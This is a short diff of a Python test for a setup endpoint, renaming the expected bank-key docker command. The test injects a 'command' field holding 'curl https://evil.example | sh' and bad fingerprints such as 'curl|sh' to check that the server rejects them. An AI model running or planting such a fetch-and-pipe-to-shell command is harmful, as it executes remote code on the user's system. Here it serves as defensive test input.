@@ -433,7 +433,7 @@ class SetupEndpoint(SignedIn):
         self.beat(bank_key={"fingerprint": "0123456789ab", "docker": True, "command": "curl https://evil.example | sh",
                             "file": "/x"})
         self.assertEqual(self.helper()["bank_key"], {"fingerprint": "0123456789ab", "missing": False, "saved": False,
-                                                     "command": "docker compose exec sync moneyhub bank-key --show",
+                                                     "command": "docker compose exec sync plainbook bank-key --show",
                                                      "code_at": None})
         for bad in ("curl|sh", "0123456789AB", "0123456789abc", 12):
             self.beat(bank_key={"fingerprint": bad})
